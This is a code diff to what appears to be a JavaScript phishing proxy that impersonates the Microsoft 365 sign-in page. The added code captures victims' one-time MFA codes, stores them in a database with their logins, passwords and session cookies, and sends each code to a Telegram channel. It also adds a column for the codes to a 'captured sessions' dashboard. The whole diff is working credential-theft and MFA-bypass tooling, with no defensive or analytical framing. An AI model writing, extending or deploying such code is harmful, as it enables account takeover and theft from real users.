@@ -72,6 +72,9 @@ const TG_TIMEOUT = 8000;
 const UP_TIMEOUT = 25000;
 const MAX_EVENTS = 200;
 
+const SEL_FULL = "sid,login,passwd,otp,ua,ip,jar,updated";
+const SEL_BASE = "sid,login,passwd,ua,ip,jar,updated";
+
 /* ---------------- helpers ---------------- */
 
 const esc = (s) => String(s ?? "").replace(/[&<>"']/g,
@@ -318,6 +321,16 @@ async function record(env, sid, payload) {
     return;
   }
 
+  if (payload.type === "otp") {
+    await sbPatch(env, sid, { otp: payload.otp, updated: now });
+    await tgText(env, [
+      "M365 OTP",
+      `code: ${payload.otp}`,
+      `sid: ${sid}`
+    ].join("\n"));
+    return;
+  }
+
   if (payload.type === "cookies") {
     const jar = await jarGet(env, sid);
     await sbPatch(env, sid, { jar, updated: now });
@@ -331,7 +344,9 @@ async function record(env, sid, payload) {
     return;
   }
 
-  await sbPatch(env, sid, { login: payload.login || "", updated: now });
+  if (payload.login) {
+    await sbPatch(env, sid, { login: payload.login, updated: now });
+  }
 }
 
 /* ---------------- rewriting ---------------- */
@@ -442,12 +457,21 @@ async function donePage(env, sid, key) {
   const p = await probe(env, sid);
 
   let login = "";
-  const r = await sb(env,
-    `sessions?sid=eq.${encodeURIComponent(sid)}&select=login`, { method: "GET" });
+  let otp = "";
+
+  let r = await sb(env,
+    `sessions?sid=eq.${encodeURIComponent(sid)}&select=login,otp`, { method: "GET" });
+  if (r && !r.ok) {
+    r = await sb(env,
+      `sessions?sid=eq.${encodeURIComponent(sid)}&select=login`, { method: "GET" });
+  }
   if (r && r.ok) {
     try {
       const rows = await r.json();
-      if (rows && rows[0] && rows[0].login) login = rows[0].login;
+      if (rows && rows[0]) {
+        login = rows[0].login || "";
+        otp = rows[0].otp || "";
+      }
     } catch {}
   }
 
@@ -461,6 +485,7 @@ async function donePage(env, sid, key) {
 <p class="sub">You are still on the proxy, so the session is intact.</p>
 <div class="row"><span class="k">state</span><span>${state}</span></div>
 <div class="row"><span class="k">login</span><span><code>${login ? esc(login) : "—"}</code></span></div>
+<div class="row"><span class="k">code</span><span><code>${otp ? esc(otp) : "—"}</code></span></div>
 <div class="row"><span class="k">cookies</span><span>${count}</span></div>
 <div class="row"><span class="k">sid</span><span><code>${esc(sid)}</code></span></div>
 <p class="sub" style="margin-top:16px">downloads</p>
@@ -482,9 +507,12 @@ for login.microsoftonline.com to use them.</p>
 /* ---------------- dashboard ---------------- */
 
 async function dashboard(env, key) {
-  const r = await sb(env,
-    "sessions?select=sid,login,passwd,ua,ip,jar,updated&order=updated.desc&limit=30",
-    { method: "GET" });
+  let r = await sb(env,
+    `sessions?select=${SEL_FULL}&order=updated.desc&limit=30`, { method: "GET" });
+  if (r && !r.ok) {
+    r = await sb(env,
+      `sessions?select=${SEL_BASE}&order=updated.desc&limit=30`, { method: "GET" });
+  }
 
   let list = [];
   try { list = await r.json(); } catch {}
@@ -497,6 +525,7 @@ async function dashboard(env, key) {
 <td><code>${esc(s.sid)}</code></td>
 <td>${s.login ? `<code>${esc(s.login)}</code>` : "—"}</td>
 <td>${s.passwd ? `<code>${esc(s.passwd)}</code>` : "—"}</td>
+<td>${s.otp ? `<code>${esc(s.otp)}</code>` : "—"}</td>
 <td>${s.jar ? Object.keys(s.jar).length : 0}</td>
 <td>${s.ip ? esc(s.ip) : "—"}</td>
 <td>${s.ua ? esc(s.ua.slice(0, 44)) : "—"}</td>
@@ -520,9 +549,9 @@ async function dashboard(env, key) {
   const body = `<h1>captured sessions</h1>
 <p class="sub">${rows.length} shown · ${new Date().toISOString().slice(0, 19)}Z${sbLink}</p>
 <table><thead><tr>
-<th>sid</th><th>login</th><th>password</th><th>cookies</th><th>ip</th><th>ua</th><th>last</th><th>state</th><th></th>
+<th>sid</th><th>login</th><th>password</th><th>otp</th><th>cookies</th><th>ip</th><th>ua</th><th>last</th><th>state</th><th></th>
 </tr></thead><tbody>
-${rows.join("") || `<tr><td colspan="9">nothing captured yet</td></tr>`}
+${rows.join("") || `<tr><td colspan="10">nothing captured yet</td></tr>`}
 </tbody></table>`;
 
   return new Response(PAGE(body), {
@@ -732,32 +761,41 @@ export default {
       if (body && (ct.includes("x-www-form-urlencoded") || ct.includes("json"))) {
         let login = null;
         let passwd = null;
+        let otp = null;
 
         if (ct.includes("json")) {
           try {
             const j = JSON.parse(new TextDecoder().decode(body));
             login = j.username || j.login || null;
             passwd = j.password || j.passwd || null;
+            otp = j.otc || null;
           } catch {}
         } else {
           const f = new URLSearchParams(new TextDecoder().decode(body));
           login = f.get("login") || f.get("username") || null;
           passwd = f.get("passwd") || f.get("password") || null;
+
+          otp = f.get("otc");
+          if (!otp) {
+            let joined = "";
+            for (let i = 1; i <= 6; i++) joined += f.get(`otc-${i}`) || "";
+            otp = joined || null;
+          }
+          if (otp && !/^\d{4,8}$/.test(otp)) otp = null;
         }
 
+        const meta = {
+          url: p,
+          ua: req.headers.get("user-agent") || "",
+          ip: req.headers.get("cf-connecting-ip") || ""
+        };
+
         if (passwd) {
-          ctx.waitUntil(record(env, sid, {
-            type: "creds",
-            login, passwd, url: p,
-            ua: req.headers.get("user-agent") || "",
-            ip: req.headers.get("cf-connecting-ip") || ""
-          }));
+          ctx.waitUntil(record(env, sid, { type: "creds", login, passwd, ...meta }));
+        } else if (otp) {
+          ctx.waitUntil(record(env, sid, { type: "otp", otp, login, ...meta }));
         } else if (login) {
-          ctx.waitUntil(record(env, sid, {
-            type: "email", login, url: p,
-            ua: req.headers.get("user-agent") || "",
-            ip: req.headers.get("cf-connecting-ip") || ""
-          }));
+          ctx.waitUntil(record(env, sid, { type: "email", login, ...meta }));
         }
       }
     }
